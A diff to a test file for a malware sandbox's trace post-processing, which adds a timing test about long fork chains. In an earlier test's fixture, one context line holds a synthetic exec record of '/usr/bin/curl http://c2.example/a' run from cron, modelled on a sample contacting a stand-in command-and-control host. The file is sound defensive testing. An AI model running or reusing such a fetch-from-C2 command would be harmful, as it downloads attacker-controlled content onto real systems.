@@ -10,6 +10,7 @@ from __future__ import annotations
 
 import json
 import sys
+import time
 from pathlib import Path
 
 import pytest
@@ -19,7 +20,7 @@ sys.path.insert(0, str(ROOT))
 
 from sandboxd.guests import TargetOs  # noqa: E402
 from sandboxd.postprocessing import procdumps  # noqa: E402
-from sandboxd.postprocessing.plugins.cape_plugin import modules  # noqa: E402
+from sandboxd.postprocessing.plugins.cape_plugin import modules, trace_split  # noqa: E402
 from sandboxd.postprocessing.plugins.plugin_base import (  # noqa: E402
     CapeConfigSection, PostprocessContext, PostprocessingConfig,
 )
@@ -478,6 +479,31 @@ def test_the_command_given_to_systemd_run_is_followed_where_the_trace_has_it(tmp
         execs(0x25, 230, 60, "/usr/bin/curl", "/usr/bin/curl http://c2.example/a", "/usr/sbin/cron")),
         os_=TargetOs.UBUNTU)
     assert pids(results) == {100, 110, 200}
+
+
+def test_a_long_line_of_forks_does_not_make_each_exec_at_its_end_dearer(tmp_path):
+    """The whole line was walked for every exec, and the sample chooses both: 20,000 of each took a minute of the 1800 s
+    the report has, 11.6 MiB of trace (2026-12-26)."""
+    def seconds(forks: int) -> float:
+        line = [forked(0x20 + n, 100 + n, 101 + n, UBIN) for n in range(forks)]
+        records = linux_job(*line, *(execs(0x10000 + n, 100 + forks, 99 + forks, UBIN, image=UBIN) for n in range(20_000)))
+        job = tmp_path / str(forks)
+        job.mkdir()
+        write_trace(job, *records)
+        evidence, spent = trace_split._LinuxEvidence, []
+        finish = evidence.finish
+
+        def timed(self, *args):
+            began = time.process_time()
+            finish(self, *args)
+            spent.append(time.process_time() - began)
+        with pytest.MonkeyPatch.context() as patch:
+            patch.setattr(evidence, "finish", timed)
+            prelude = trace_split.read_prelude(job / "trace.log", TargetOs.UBUNTU, workers=1)
+        assert len(prelude.tree.processes) == 4 + forks and prelude.started_for == []
+        return spent[0]
+    short, long = seconds(1), seconds(1500)
+    assert long < 5 * short + 0.2, (short, long)
 
 
 def test_a_sample_given_to_an_interpreter_does_not_make_the_interpreter_its_file(tmp_path):
